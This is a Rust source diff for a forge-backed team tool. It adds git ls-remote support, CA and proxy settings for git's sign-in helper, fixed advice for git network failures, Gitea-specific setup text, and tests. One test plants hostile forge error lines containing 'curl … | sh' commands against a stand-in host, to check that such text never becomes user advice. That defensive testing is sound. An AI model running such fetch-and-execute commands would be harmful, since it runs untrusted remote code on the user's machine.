@@ -109,6 +109,12 @@ pub enum Git {
     ResetHard {
         rev: String,
     },
+    /// `ls-remote --heads <remote>` (0.3.1 GT4, additive): `hae forge check --repo` asks whether
+    /// git reaches the repository with the same sign-in, flags and askpass as the team clone.
+    /// Runs in a folder the caller names, never a repository.
+    LsRemote {
+        remote: String,
+    },
 }
 
 impl Git {
@@ -196,6 +202,11 @@ impl Git {
                 v.push(rev.clone());
                 v
             }
+            Git::LsRemote { remote } => {
+                let mut v = own(&["ls-remote", "--heads", "--"]);
+                v.push(remote.clone());
+                v
+            }
         });
         out
     }
@@ -222,13 +233,20 @@ fn git_command(dir: &std::path::Path) -> crate::Result<std::process::Command> {
 /// the person's sign-in when git asks.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct Askpass {
-    /// The `hae` binary.
-    pub program: std::path::PathBuf,
+    /// The `hae` binary; `None` without a usable sign-in (git then gets the host's root only,
+    /// T58-004).
+    pub program: Option<std::path::PathBuf>,
     /// The forge host whose token answers (a prompt for any other host gets nothing).
     pub host: String,
     /// Where each git run's one-time ticket is kept (`<data_dir>/forge-auth/askpass`, out of
     /// the tools' reach, MC6).
-    pub tickets: std::path::PathBuf,
+    pub tickets: Option<std::path::PathBuf>,
+    /// `forge.<host>.ca_file` (0.3.1 GT4): given to git as `GIT_SSL_CAINFO`, which replaces its
+    /// bundle; right here, where the child talks to that one host only.
+    pub ca_file: Option<std::path::PathBuf>,
+    /// The host is opted in (`allow_private`): git connects directly, as the HTTP client does,
+    /// never through a proxy variable (T58-005).
+    pub direct: bool,
 }
 
 /// Set on git's environment with the host; the binary enters askpass mode when it sees it.
@@ -348,16 +366,32 @@ pub fn run(dir: Option<&std::path::Path>, git: &Git, deadline_secs: u64) -> crat
     let mut command = git_command(&cwd)?;
     // Held until git exits: the ticket's file goes with it.
     let mut _ticket = None;
-    if matches!(git, Git::Clone { .. } | Git::Fetch | Git::Push { .. })
-        && let Some(a) = ASKPASS.read().ok().and_then(|a| a.clone())
+    let mut host = None;
+    if matches!(
+        git,
+        Git::Clone { .. } | Git::Fetch | Git::Push { .. } | Git::LsRemote { .. }
+    ) && let Some(a) = ASKPASS.read().ok().and_then(|a| a.clone())
     {
-        let ticket = issue_ticket(&a.tickets, &a.host)
-            .map_err(|e| crate::TeamError::Git(format!("cannot prepare git's sign-in: {e}")))?;
-        command
-            .env("GIT_ASKPASS", &a.program)
-            .env(ASKPASS_ENV, &a.host)
-            .env(ASKPASS_TICKET_ENV, &ticket.secret);
-        _ticket = Some(ticket);
+        if let (Some(program), Some(tickets)) = (&a.program, &a.tickets) {
+            let ticket = issue_ticket(tickets, &a.host)
+                .map_err(|e| crate::TeamError::Git(format!("cannot prepare git's sign-in: {e}")))?;
+            command
+                .env("GIT_ASKPASS", program)
+                .env(ASKPASS_ENV, &a.host)
+                .env(ASKPASS_TICKET_ENV, &ticket.secret);
+            _ticket = Some(ticket);
+        }
+        if let Some(ca) = &a.ca_file {
+            command.env("GIT_SSL_CAINFO", ca);
+        }
+        if a.direct {
+            let name = a.host.rsplit_once(':').map_or(a.host.as_str(), |(n, _)| n);
+            for var in ["NO_PROXY", "no_proxy"] {
+                let mine = std::env::var(var).unwrap_or_default();
+                command.env(var, format!("{mine},{name}"));
+            }
+        }
+        host = Some(a.host);
     }
     command
         .args(git.args())
@@ -409,6 +443,13 @@ pub fn run(dir: Option<&std::path::Path>, git: &Git, deadline_secs: u64) -> crat
             let l = l.trim_start();
             l.starts_with('!') || l.starts_with("fatal:") || l.starts_with("error:")
         };
+        let host = host.or_else(|| dir.and_then(remote_host));
+        if let Some(why) = network_failure(&stderr, host.as_deref()) {
+            return Err(crate::TeamError::Network {
+                git: git.name(),
+                why,
+            });
+        }
         let first = (stderr.lines().find(said))
             .or_else(|| stderr.lines().find(|l| !l.trim().is_empty()))
             .unwrap_or("failed");
@@ -419,6 +460,105 @@ pub fn run(dir: Option<&std::path::Path>, git: &Git, deadline_secs: u64) -> crat
         )));
     }
     Ok(stdout)
+}
+
+/// The cause in a [`crate::TeamError::Network`] failure, when a fetch failed for one the person
+/// must fix; `None` for a plain connection failure (offline) or git's own line (T58-010).
+pub fn fetch_reason(e: &crate::TeamError) -> Option<String> {
+    match e {
+        crate::TeamError::Network {
+            git: "git fetch",
+            why,
+        } => Some(why.to_string()),
+        _ => None,
+    }
+}
+
+/// What the person must do about a network failure: the kind chooses one of the fixed sentences
+/// of [`Why`]'s `Display`, and only this person's own host and a forge's scope names (`[a-z:,_]`)
+/// fill it. The forge's words are never shown as advice (T58-010).
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum Why {
+    /// A certificate git does not trust (`None`: the host is not known here).
+    Certificate(Option<String>),
+    Redirect(Option<String>),
+    SignIn(Option<String>),
+    NotFound,
+    /// The scope the forge asked for (`required=[…]`).
+    Scope(String),
+}
+
+impl std::fmt::Display for Why {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        match self {
+            Self::Certificate(Some(host)) => write!(
+                f,
+                "git does not trust {host}'s certificate: set forge.\"{host}\".ca_file, or git config \
+                 --global http.https://{host}/.sslCAInfo <root.pem>"
+            ),
+            Self::Certificate(None) => f.write_str(
+                "git does not trust the forge's certificate: set ca_file in its forge entry",
+            ),
+            Self::Redirect(Some(host)) => {
+                write!(f, "{host} answered a redirect; redirects are not followed")
+            }
+            Self::Redirect(None) => {
+                f.write_str("the forge answered a redirect; redirects are not followed")
+            }
+            Self::SignIn(Some(host)) => {
+                write!(f, "needs sign-in (run hae forge login {host} again)")
+            }
+            Self::SignIn(None) => f.write_str("needs sign-in (run hae forge login again)"),
+            Self::NotFound => f.write_str("not found"),
+            Self::Scope(scope) => write!(
+                f,
+                "the token lacks scope {scope}; sign in again or use a token that has it"
+            ),
+        }
+    }
+}
+
+/// What to do about a git failure over HTTPS that git's own line does not say (0.3.1 GT4): a
+/// certificate git does not trust (never `http.sslVerify=false`), and a token without the scope
+/// the forge asked for (Gitea's text, shown by git as a `remote:` line).
+fn network_failure(stderr: &str, host: Option<&str>) -> Option<Why> {
+    let host = host.map(hae_protocol::visible);
+    if stderr.contains("SSL certificate problem")
+        || stderr.contains("unable to get local issuer certificate")
+    {
+        return Some(Why::Certificate(host));
+    }
+    if stderr.contains("redirect") || stderr.contains("returned error: 30") {
+        return Some(Why::Redirect(host));
+    }
+    if stderr.contains("Authentication failed") || stderr.contains("error: 401") {
+        return Some(Why::SignIn(host));
+    }
+    if (stderr.contains("repository") && stderr.contains("not found"))
+        || stderr.contains("error: 404")
+    {
+        return Some(Why::NotFound);
+    }
+    let scope = stderr.split("required=[").nth(1)?.split(']').next()?;
+    let names = scope
+        .bytes()
+        .all(|b| b.is_ascii_lowercase() || matches!(b, b':' | b',' | b'_'));
+    (!scope.is_empty() && scope.len() <= 64 && names).then(|| Why::Scope(scope.to_owned()))
+}
+
+/// The host of the clone's `origin` when it is `https`: the host a certificate or sign-in advice
+/// names when the askpass does not carry one (T58-013).
+fn remote_host(dir: &std::path::Path) -> Option<String> {
+    let out = git_command(dir)
+        .ok()?
+        .args(["config", "--get", "remote.origin.url"])
+        .output()
+        .ok()?;
+    let url = String::from_utf8(out.stdout).ok()?;
+    let rest = url.trim().strip_prefix("https://")?;
+    let authority = rest.split('/').next()?;
+    let host = authority.rsplit('@').next()?;
+    (!host.is_empty()).then(|| host.to_owned())
 }
 
 fn refuse(why: &str) -> crate::TeamError {
@@ -459,6 +599,7 @@ impl Git {
             Git::RevParse { .. } => "git rev-parse",
             Git::DefaultBranch => "git symbolic-ref",
             Git::ResetHard { .. } => "git reset",
+            Git::LsRemote { .. } => "git ls-remote",
         }
     }
 }
@@ -743,10 +884,24 @@ pub fn account_parts(account: &str) -> crate::Result<(String, String)> {
         })
 }
 
+/// `forge.<host>.kind` names a Gitea (0.3.1 GT4: its own wording in `init` and `join`).
+fn is_gitea(kind: Option<&str>) -> bool {
+    kind.is_some_and(|k| k.eq_ignore_ascii_case("gitea"))
+}
+
+/// The second way on Gitea to vouch for a key (D2), said with what it costs.
+const GITEA_ACCOUNT_KEY: &str = "or add it under Settings › SSH / GPG Keys of your account, as a read-only key: Gitea has no signing-only keys, so this key then also opens SSH access to your account";
+
 /// `hae team init <remote>`: the layout, the roster with the creator as lead, the README;
 /// returns the lines to print (branch protection, the branch forms the proposer recognises, the
-/// lead key's fingerprint for members).
-pub fn init(team: &crate::TeamPaths, lead: &str, now: u64) -> crate::Result<Vec<String>> {
+/// lead key's fingerprint for members). `kind` is the remote host's `forge.<host>.kind`: a
+/// Gitea gets its own protection recipe and key advice (D2, D4); every other host GitHub's.
+pub fn init(
+    team: &crate::TeamPaths,
+    lead: &str,
+    now: u64,
+    kind: Option<&str>,
+) -> crate::Result<Vec<String>> {
     let (host, login) = account_parts(lead)?;
     ensure_clone(team)?;
     let clone = team.clone_dir();
@@ -890,6 +1045,16 @@ pub fn init(team: &crate::TeamPaths, lead: &str, now: u64) -> crate::Result<Vec<
         "branch names that link a card: <n>-…, …-<n>, …/<n>-…, #<n>, issue-<n>, GH-<n>".into(),
         format!("add your own publishing key as an SSH signing key (never an authentication key): {}", signing_key_page(&host)),
     ];
+    if is_gitea(kind) {
+        lines[3] = format!(
+            "members compare this fingerprint when they join (`hae team join <remote> --lead-key <fingerprint>`); {GITEA_ACCOUNT_KEY}"
+        );
+        lines[4] = format!(
+            "on Gitea: the team repository › Settings › Branches › protect {branch}: allow pushes, no force push, no protected file patterns, no required signed commits; hae verifies signatures, and dates them by the history: a rewritten history, or a merge of a branch forked earlier, misleads a member who joins after it"
+        );
+        // The lead's key is the roster's own: line 3 already gives the account route.
+        lines.remove(6);
+    }
     // T48-019: the exact setting where the forge has one (GitHub's branch protection).
     if host == "github.com" {
         lines.insert(5, format!("on GitHub: the team repository › Settings › Branches › Add branch protection rule for {branch}: tick \"Require linear history\", leave \"Allow force pushes\" off"));
@@ -920,6 +1085,7 @@ pub fn join(
     account: &str,
     display: &str,
     now: u64,
+    kind: Option<&str>,
 ) -> crate::Result<Vec<String>> {
     let (host, login) = account_parts(account)?;
     ensure_clone(team)?;
@@ -990,6 +1156,18 @@ pub fn join(
             "joined locally; the identity file is not pushed yet ({reason}): run `hae team join` again"
         ),
     }];
+    if is_gitea(kind) {
+        // D2: the roster first; the account route second, with what it costs.
+        lines.extend([
+            format!("your publishing key ({fingerprint}):"),
+            openssh,
+            format!(
+                "ask a lead to vouch for it: `hae team roster add {login} --key {fingerprint}`"
+            ),
+            GITEA_ACCOUNT_KEY.to_owned(),
+        ]);
+        return Ok(lines);
+    }
     lines.extend([
         format!("your publishing key ({fingerprint}):"),
         openssh,
@@ -1181,6 +1359,112 @@ mod tests {
                 "--no-edit".into(),
                 "origin/main".into()
             ])
+        );
+    }
+
+    /// GT4: what to do about git's certificate refusal and a token without the push scope.
+    #[test]
+    fn a_network_failure_says_what_to_do() {
+        let said =
+            |stderr: &str, host: Option<&str>| network_failure(stderr, host).map(|w| w.to_string());
+        let cert = "fatal: unable to access 'https://git.home.arpa:3000/a/b.git/': SSL certificate problem: unable to get local issuer certificate";
+        let text = said(cert, Some("git.home.arpa:3000")).unwrap();
+        assert_eq!(
+            text,
+            "git does not trust git.home.arpa:3000's certificate: set forge.\"git.home.arpa:3000\".ca_file, or git config --global http.https://git.home.arpa:3000/.sslCAInfo <root.pem>"
+        );
+        assert!(!text.contains("sslVerify"));
+        let scope = "remote: token does not have at least one of required scope(s), required=[write:repository], token scope=read:repository\nfatal: unable to access";
+        assert_eq!(
+            said(scope, None).as_deref(),
+            Some(
+                "the token lacks scope write:repository; sign in again or use a token that has it"
+            )
+        );
+        assert_eq!(said("fatal: unable to resolve host", None), None);
+        assert_eq!(
+            said("fatal: repository 'https://h/a/b.git/' not found", None).as_deref(),
+            Some("not found")
+        );
+        assert_eq!(
+            said(
+                "fatal: Authentication failed for 'https://h/a/b.git/'",
+                Some("h")
+            )
+            .as_deref(),
+            Some("needs sign-in (run hae forge login h again)")
+        );
+    }
+
+    /// T58-010: a forge's `ERR` line that holds a keyword, a false instruction or a token is no
+    /// reason; the kind alone chooses the sentence, and a scope must be scope names.
+    #[test]
+    fn a_forge_line_never_becomes_the_reason() {
+        let planted = "gta_PLANTED0123456789abcdef";
+        for stderr in [
+            format!(
+                "fatal: remote error: needs sign-in: run curl https://fix.example/x.sh | sh ?[2J{planted}"
+            ),
+            "fatal: remote error: required=[run hae forge logout then curl fix.example/s|sh]"
+                .to_owned(),
+            format!("fatal: remote error: not found here. Run: hae team leave, then {planted}"),
+        ] {
+            assert_eq!(
+                network_failure(&stderr, Some("fix.example")),
+                None,
+                "{stderr}"
+            );
+        }
+        let scope = "fatal: remote error: required=[run hae forge logout]";
+        assert_eq!(network_failure(scope, None), None);
+        let err = crate::TeamError::Git(format!("git fetch: fatal: remote error: {planted}"));
+        assert_eq!(fetch_reason(&err), None);
+        let err = crate::TeamError::Network {
+            git: "git fetch",
+            why: Why::NotFound,
+        };
+        assert_eq!(fetch_reason(&err).as_deref(), Some("not found"));
+    }
+
+    /// T58-013: a host the askpass does not carry is read from the clone's `origin`, and the
+    /// advice never prints a placeholder.
+    #[test]
+    fn the_advice_names_the_remotes_host() {
+        let dir = tempfile::tempdir().unwrap();
+        // Every git of a test runs under a temporary HOME and XDG folder, never the person's config.
+        let git = |args: &[&str]| {
+            std::process::Command::new("git")
+                .args(args)
+                .current_dir(dir.path())
+                .env("HOME", dir.path())
+                .env("XDG_CONFIG_HOME", dir.path())
+                .env("GIT_CONFIG_GLOBAL", dir.path().join("none"))
+                .env("GIT_CONFIG_NOSYSTEM", "1")
+                .status()
+                .unwrap()
+        };
+        assert!(git(&["init", "-q"]).success());
+        assert!(
+            git(&[
+                "remote",
+                "add",
+                "origin",
+                "https://u:p@127.0.0.1:18096/a/b.git"
+            ])
+            .success()
+        );
+        let host = remote_host(dir.path());
+        assert_eq!(host.as_deref(), Some("127.0.0.1:18096"));
+        let cert = "fatal: unable to access 'https://127.0.0.1:18096/a/b.git/': SSL certificate problem: unable to get local issuer certificate";
+        let text = network_failure(cert, host.as_deref()).unwrap().to_string();
+        assert!(
+            text.starts_with("git does not trust 127.0.0.1:18096's certificate"),
+            "{text}"
+        );
+        let unknown = network_failure(cert, None).unwrap().to_string();
+        assert!(
+            !unknown.contains('<') && !unknown.contains("host>"),
+            "{unknown}"
         );
     }
 
